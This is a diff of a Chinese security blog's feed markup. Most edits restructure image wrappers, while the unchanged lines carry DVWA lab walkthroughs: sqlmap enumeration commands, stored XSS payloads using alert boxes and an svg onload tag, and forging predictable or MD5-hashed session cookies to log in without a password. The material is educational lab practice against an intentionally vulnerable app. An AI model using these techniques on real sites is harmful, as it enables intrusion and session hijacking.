-             loading="lazy" decoding="async" width="573" height="181"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-e11d59fdcd66.webp">
+    <img src="/images/blog/blog-e11d59fdcd66.webp"
+         alt="sqlmap 列出 5 个可用数据库"
+         
+         loading="lazy" decoding="async" width="573" height="181"/>
+</a>
 </p>
 <div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -4215,14 +4019,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sqlmap -r &#34;C:\Users\yuexuan\Desktop\1.txt&#34; --second-url &#34;http://dvwa/vulnerabilities/sqli_blind/&#34; --batch -D dvwa --tables
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-661137376941.webp">
-        <img src="/images/blog/blog-661137376941.webp"
-             alt="sqlmap 列出 dvwa 库的 2 张表：guestbook、users"
-             
-             loading="lazy" decoding="async" width="481" height="177"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-661137376941.webp">
+    <img src="/images/blog/blog-661137376941.webp"
+         alt="sqlmap 列出 dvwa 库的 2 张表：guestbook、users"
+         
+         loading="lazy" decoding="async" width="481" height="177"/>
+</a>
 </p>
 <div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -4232,14 +4034,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sqlmap -r &#34;C:\Users\yuexuan\Desktop\1.txt&#34; --second-url &#34;http://dvwa/vulnerabilities/sqli_blind/&#34; --batch -D dvwa -T users --columns
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-819e51f3b297.webp">
-        <img src="/images/blog/blog-819e51f3b297.webp"
-             alt="sqlmap 列出 users 表的 8 个字段"
-             
-             loading="lazy" decoding="async" width="618" height="439"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-819e51f3b297.webp">
+    <img src="/images/blog/blog-819e51f3b297.webp"
+         alt="sqlmap 列出 users 表的 8 个字段"
+         
+         loading="lazy" decoding="async" width="618" height="439"/>
+</a>
 </p>
 <div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -4333,14 +4133,12 @@
       <pubDate>Sun, 22 Sep 2024 12:21:39 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-stored-cross-site-scripting-%E5%AD%98%E5%82%A8%E5%9E%8B-xss/</guid>
       <description>DVWA Stored Cross Site Scripting (存储型 XSS) 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwastored-cross-site-scripting-存储型-xss">DVWAStored Cross Site Scripting (存储型 XSS)</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwastored-cross-site-scripting-存储型-xss">DVWAStored Cross Site Scripting (存储型 XSS)</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -4420,42 +4218,34 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&lt;script&gt;alert(/XSS/)&lt;/script&gt;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-1c0766d1db86.webp">
-        <img src="/images/blog/blog-1c0766d1db86.webp"
-             alt="Stored XSS 页面，Name 填 12、Message 填 "
-             
-             loading="lazy" decoding="async" width="1351" height="1033"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-1c0766d1db86.webp">
+    <img src="/images/blog/blog-1c0766d1db86.webp"
+         alt="Stored XSS 页面，Name 填 12、Message 填 "
+         
+         loading="lazy" decoding="async" width="1351" height="1033"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-cd714dda34e4.webp">
-        <img src="/images/blog/blog-cd714dda34e4.webp"
-             alt="提交后立即弹出 /XSS/"
-             
-             loading="lazy" decoding="async" width="1378" height="268"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-cd714dda34e4.webp">
+    <img src="/images/blog/blog-cd714dda34e4.webp"
+         alt="提交后立即弹出 /XSS/"
+         
+         loading="lazy" decoding="async" width="1378" height="268"/>
+</a>
 </p>
 <p>进入Home标签页，再回到XSS（Stored）页面，仍然可以成功，证明存储型XSS攻击成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-021b2b46e3bb.webp">
-        <img src="/images/blog/blog-021b2b46e3bb.webp"
-             alt="左侧菜单的 Home 与 XSS (Stored) 被红框标出"
-             
-             loading="lazy" decoding="async" width="914" height="831"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-021b2b46e3bb.webp">
+    <img src="/images/blog/blog-021b2b46e3bb.webp"
+         alt="左侧菜单的 Home 与 XSS (Stored) 被红框标出"
+         
+         loading="lazy" decoding="async" width="914" height="831"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-25ca6601ee61.webp">
-        <img src="/images/blog/blog-25ca6601ee61.webp"
-             alt="重新打开页面，弹窗依旧触发，说明脚本已经存进数据库"
-             
-             loading="lazy" decoding="async" width="1368" height="279"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-25ca6601ee61.webp">
+    <img src="/images/blog/blog-25ca6601ee61.webp"
+         alt="重新打开页面，弹窗依旧触发，说明脚本已经存进数据库"
+         
+         loading="lazy" decoding="async" width="1368" height="279"/>
+</a>
 </p>
 <p>（如果需要删除数据库中存在的XSS代码，进入dvwa数据库中guestbook表，选择性删除数据。）</p>
 <div class="highlight"><div class="chroma">
@@ -4569,14 +4359,12 @@
 </span></span><span class="line"><span class="cl">//双写绕过
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-d36fe484bf08.webp">
-        <img src="/images/blog/blog-d36fe484bf08.webp"
-             alt="开发者工具里 input 的 maxlength=100（红框），下方留言列表显示 alert(/XSS/)"
-             
-             loading="lazy" decoding="async" width="1520" height="695"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d36fe484bf08.webp">
+    <img src="/images/blog/blog-d36fe484bf08.webp"
+         alt="开发者工具里 input 的 maxlength=100（红框），下方留言列表显示 alert(/XSS/)"
+         
+         loading="lazy" decoding="async" width="1520" height="695"/>
+</a>
 </p>
 <h3 id="high">High</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -4646,14 +4434,12 @@
 </span></span><span class="line"><span class="cl"><span class="o">&lt;</span><span class="n">svg</span> <span class="n">onload</span><span class="o">=</span><span class="n">alert</span><span class="p">(</span><span class="o">/</span><span class="n">XSS</span><span class="o">/</span><span class="p">)</span><span class="o">&gt;</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-8294d88d31bc.webp">
-        <img src="/images/blog/blog-8294d88d31bc.webp"
-             alt="改用  绕过长度限制，红框仍标着 maxlength"
-             
-             loading="lazy" decoding="async" width="1600" height="516"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-8294d88d31bc.webp">
+    <img src="/images/blog/blog-8294d88d31bc.webp"
+         alt="改用  绕过长度限制，红框仍标着 maxlength"
+         
+         loading="lazy" decoding="async" width="1600" height="516"/>
+</a>
 </p>
 <h3 id="impossible">Impossible</h3><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -4731,14 +4517,12 @@
       <pubDate>Sat, 21 Sep 2024 12:25:16 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-weak-session-ids%E5%BC%B1%E4%BC%9A%E8%AF%9D/</guid>
       <description>DVWA Weak Session IDs（弱会话） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwa-weaksessionids弱会话">DVWA WeakSessionIDs（弱会话）</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwa-weaksessionids弱会话">DVWA WeakSessionIDs（弱会话）</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -4781,33 +4565,27 @@
 </div>
 </div><p>Low级别的cookie生成方式：如果 $cookie_value不存在就设为0，存在则$ cookie_value加1，最后以dvwaSession=$cookie_value呈现。</p>
 <p>2、使用BurpSuite抓包，如下：</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-5fe91a7dc947.webp">
-        <img src="/images/blog/blog-5fe91a7dc947.webp"
-             alt="Burp 抓到的请求，红框 dvwaSession=1"
-             
-             loading="lazy" decoding="async" width="1373" height="481"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-5fe91a7dc947.webp">
+    <img src="/images/blog/blog-5fe91a7dc947.webp"
+         alt="Burp 抓到的请求，红框 dvwaSession=1"
+         
+         loading="lazy" decoding="async" width="1373" height="481"/>
+</a>
 </p>
 <p>每重放一次，dvwaSession值加1。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-52d3e2d0a27b.webp">
-        <img src="/images/blog/blog-52d3e2d0a27b.webp"
-             alt="下一条请求 dvwaSession=2，说明取值可以被预测"
-             
-             loading="lazy" decoding="async" width="1366" height="412"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-52d3e2d0a27b.webp">
+    <img src="/images/blog/blog-52d3e2d0a27b.webp"
+         alt="下一条请求 dvwaSession=2，说明取值可以被预测"
+         
+         loading="lazy" decoding="async" width="1366" height="412"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-e6d43b8e4dfa.webp">
-        <img src="/images/blog/blog-e6d43b8e4dfa.webp"
-             alt="请求头里 Cookie 的 dvwaSession=4（高亮）"
-             
-             loading="lazy" decoding="async" width="811" height="417"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-e6d43b8e4dfa.webp">
+    <img src="/images/blog/blog-e6d43b8e4dfa.webp"
+         alt="请求头里 Cookie 的 dvwaSession=4（高亮）"
+         
+         loading="lazy" decoding="async" width="811" height="417"/>
+</a>
 </p>
 <p>构造Payload：</p>
 <div class="highlight"><div class="chroma">
@@ -4819,14 +4597,12 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p>使用火狐浏览器的hackbarV2，粘贴URL和cookie，提交(Execute)，实现免密码登录。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-89ee610a8ebc.webp">
-        <img src="/images/blog/blog-89ee610a8ebc.webp"
-             alt="HackBar 里设置 URL 与 Cookie dvwaSession=4 重放"
-             
-             loading="lazy" decoding="async" width="1399" height="1171"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-89ee610a8ebc.webp">
+    <img src="/images/blog/blog-89ee610a8ebc.webp"
+         alt="HackBar 里设置 URL 与 Cookie dvwaSession=4 重放"
+         
+         loading="lazy" decoding="async" width="1399" height="1171"/>
+</a>
 </p>
 <h3 id="medium-level">Medium Level</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -4856,42 +4632,34 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>Medium Level的cookie值由时间戳生成。抓包如下：</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-fb25e07e901d.webp">
-        <img src="/images/blog/blog-fb25e07e901d.webp"
-             alt="medium 级别 dvwaSession=1715927707，实际是时间戳"
-             
-             loading="lazy" decoding="async" width="1367" height="416"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-fb25e07e901d.webp">
+    <img src="/images/blog/blog-fb25e07e901d.webp"
+         alt="medium 级别 dvwaSession=1715927707，实际是时间戳"
+         
+         loading="lazy" decoding="async" width="1367" height="416"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-48e77e96c0be.webp">
-        <img src="/images/blog/blog-48e77e96c0be.webp"
-             alt="同级别再点一次 Generate，仍是时间戳形式"
-             
-             loading="lazy" decoding="async" width="1350" height="414"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-48e77e96c0be.webp">
+    <img src="/images/blog/blog-48e77e96c0be.webp"
+         alt="同级别再点一次 Generate，仍是时间戳形式"
+         
+         loading="lazy" decoding="async" width="1350" height="414"/>
+</a>
 </p>
 <p>2、获取对应时间的时间戳，拼接到cookie中提交，即可登录成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-c9692ef286f4.webp">
-        <img src="/images/blog/blog-c9692ef286f4.webp"
-             alt="在线时间戳转换：1715927894 对应 2024-05-17 14:38:13"
-             
-             loading="lazy" decoding="async" width="901" height="265"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-c9692ef286f4.webp">
+    <img src="/images/blog/blog-c9692ef286f4.webp"
+         alt="在线时间戳转换：1715927894 对应 2024-05-17 14:38:13"
+         
+         loading="lazy" decoding="async" width="901" height="265"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-436263c06467.webp">
-        <img src="/images/blog/blog-436263c06467.webp"
-             alt="HackBar 里把 Cookie 改成算出的时间戳"
-             
-             loading="lazy" decoding="async" width="1396" height="1070"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-436263c06467.webp">
+    <img src="/images/blog/blog-436263c06467.webp"
+         alt="HackBar 里把 Cookie 改成算出的时间戳"
+         
+         loading="lazy" decoding="async" width="1396" height="1070"/>
+</a>
 </p>
 <h3 id="high-level">High Level</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -4929,23 +4697,19 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>cookie值的初始生成与Low level一致，对cookie值进行MD5加密后作为cookie值。抓包如下：</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-b1e62a7d0dcc.webp">
-        <img src="/images/blog/blog-b1e62a7d0dcc.webp"
-             alt="high 级别 dvwaSession=c9f0f895fb98ab9159f51fd0297e236d，是 32 位 MD5"
-             
-             loading="lazy" decoding="async" width="1515" height="413"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-b1e62a7d0dcc.webp">
+    <img src="/images/blog/blog-b1e62a7d0dcc.webp"
+         alt="high 级别 dvwaSession=c9f0f895fb98ab9159f51fd0297e236d，是 32 位 MD5"
+         
+         loading="lazy" decoding="async" width="1515" height="413"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-998c770fe7c3.webp">
-        <img src="/images/blog/blog-998c770fe7c3.webp"
-             alt="MD5 反查该值，得到明文 8"
-             
-             loading="lazy" decoding="async" width="997" height="324"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-998c770fe7c3.webp">
+    <img src="/images/blog/blog-998c770fe7c3.webp"
+         alt="MD5 反查该值，得到明文 8"
+         
+         loading="lazy" decoding="async" width="997" height="324"/>
+</a>
 </p>
 <p>2、将从0增加的整数进行MD5加密，MD5值作为cookie值，构造Payload提交：</p>
 <div class="highlight"><div class="chroma">
@@ -4956,24 +4720,20 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dvwaSession=cfcd208495d565ef66e7dff9f98764da; dvwaSession=1715928053; PHPSESSID=26ks0v1tpvqsu15da00mn3i2cq; security=high
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-d4bd57046d8c.webp">
-        <img src="/images/blog/blog-d4bd57046d8c.webp"
-             alt="MD5 工具把 0 加密成 cfcd208495d565ef66e7dff9f98764da"
-             
-             loading="lazy" decoding="async" width="1441" height="157"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d4bd57046d8c.webp">
+    <img src="/images/blog/blog-d4bd57046d8c.webp"
+         alt="MD5 工具把 0 加密成 cfcd208495d565ef66e7dff9f98764da"
+         
+         loading="lazy" decoding="async" width="1441" height="157"/>
+</a>
 </p>
 <p>我的是新的页面，所以cookie值为0</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-287b55f8671b.webp">
-        <img src="/images/blog/blog-287b55f8671b.webp"
-             alt="HackBar 同时带两个 dvwaSession，尝试覆盖旧值"
-             
-             loading="lazy" decoding="async" width="1430" height="1067"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-287b55f8671b.webp">
+    <img src="/images/blog/blog-287b55f8671b.webp"
+         alt="HackBar 同时带两个 dvwaSession，尝试覆盖旧值"
+         
+         loading="lazy" decoding="async" width="1430" height="1067"/>
+</a>
 </p>
 <h3 id="impossible-level">Impossible Level</h3><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
